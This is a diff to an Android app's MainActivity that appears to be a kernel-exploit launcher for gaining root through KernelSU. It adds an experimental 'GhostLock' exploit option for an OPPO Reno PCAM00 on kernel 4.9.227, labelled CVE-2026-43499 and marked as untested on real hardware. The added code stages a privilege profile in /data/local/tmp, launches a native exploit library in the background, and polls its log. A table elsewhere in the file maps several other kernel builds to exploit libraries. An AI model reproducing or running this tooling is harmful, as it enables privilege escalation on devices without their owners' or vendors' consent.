@@ -114,6 +114,8 @@ public class MainActivity extends Activity {
 
     /* release, runner library, runner argument, payload command (optional) */
     private static final String[][] MAP = {
+            // OPPO Reno PCAM00 Android 11 (4.9.227-perf+) experimental GhostLock
+            {"4.9.227-perf+", "libghostlock49.so", "--load-prebuilt-profile", ""},
             // 6.1.157 - OnePlus 12 / Ace5 / 13R family
             {"6.1.157-android14-11-o-g3d5d51510424", "libk61157.so", "ksu", "yes"},
             {"6.1.157-android14-11-o-ge6e1b4945763", "libk61157.so", "ksu", "yes"},
@@ -1380,6 +1382,13 @@ public class MainActivity extends Activity {
         if (row == null) return out;
         String rel = row[0];
 
+        if (rel.equals("4.9.227-perf+")) {
+            out.add(new Option("ghostlock49-pcam00", "CVE-2026-43499 · GhostLock 4.9 (实验)",
+                    "OPPO Reno PCAM00 4.9.227 profile · 未真机验证", "ghostlock",
+                    "libghostlock49.so", "", ""));
+            return out;
+        }
+
         /* ---- CVE-2026-99491 ---- */
         if (rel.equals("6.12.69-android16-6-g5fd39602326e-ab16372235-4k")) {
             out.add(new Option("cve99491-g5fd", "CVE-2026-99491",
@@ -1738,6 +1747,51 @@ public class MainActivity extends Activity {
                 last = tail;
             if (tail.contains("TOOL_RC="))
                 break;
+        }
+        return last;
+    }
+
+    private String runGhostlock(String[] baseEnv) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        File dir = new File(getExternalFilesDir(null), "ghostlock49");
+        if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
+        File profile = copyAsset("profile_pcam00_4.9.227.priv1",
+                new File(dir, "profile.priv1"));
+        String work = "/data/local/tmp/ghostlock49";
+        String logPath = "/data/local/tmp/ghostlock49.log";
+        String ksuLog = "/data/local/tmp/ghostlock49_ksu.log";
+        String ksud = "";
+        try {
+            ksud = getPackageManager().getApplicationInfo(managerPkg, 0)
+                    .nativeLibraryDir + "/libksud.so";
+        } catch (Throwable ignored) {}
+        String[] preps = {
+                "mkdir -p " + work,
+                "cp '" + profile.getAbsolutePath() + "' " + work + "/profile.priv1",
+                "chmod 644 " + work + "/profile.priv1"
+        };
+        for (String pc : preps) {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("GhostLock 4.9 部署失败: " + out.trim());
+        }
+        String env = "LSPRIVILEGE_HOME='" + work + "' LSPRIVILEGE_KSU_LOG='" + ksuLog + "'";
+        if (!ksud.isEmpty()) env += " LSPRIVILEGE_KSUD='" + ksud + "'";
+        String bg = "( " + env + " setsid '" + nativeDir + "/libghostlock49.so'"
+                + " --load-prebuilt-profile '" + work + "/profile.priv1'"
+                + " </dev/null > " + logPath + " 2>&1;"
+                + " echo GHOSTLOCK49_RC=$? >> " + logPath + " ) & sleep 1; echo GHOSTLOCK49_STARTED";
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
+        append("[*] 启动 GhostLock 4.9: " + launch.trim());
+        if (!launch.contains("GHOSTLOCK49_STARTED"))
+            throw new Exception("GhostLock 4.9 启动失败: " + launch.trim());
+        String last = "";
+        for (int i = 0; i < 180; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 240 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
+            if (tail.contains("GHOSTLOCK49_RC=")) break;
         }
         return last;
     }
@@ -2708,7 +2762,9 @@ public class MainActivity extends Activity {
                         "/data/local/tmp/cve99491/exp.log",
                         "/data/local/tmp/cve99491/exp2.log",
                         "/data/local/tmp/shark_ic.log",
-                        "/data/local/tmp/shark_last.log"
+                        "/data/local/tmp/shark_last.log",
+                        "/data/local/tmp/ghostlock49.log",
+                        "/data/local/tmp/ghostlock49_ksu.log"
                 };
                 for (String f : files) {
                     sb.append("===== ").append(f).append(" =====\n");
@@ -2881,6 +2937,12 @@ public class MainActivity extends Activity {
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 Timer 引擎，最长等待 360 秒…");
                         chainOut = runTimer(baseEnv);
+                        append(chainOut);
+                    } else if ("ghostlock".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 GhostLock 4.9 引擎，最长等待 360 秒…");
+                        chainOut = runGhostlock(baseEnv);
                         append(chainOut);
                     } else {
                         List<String> env = new ArrayList<String>();
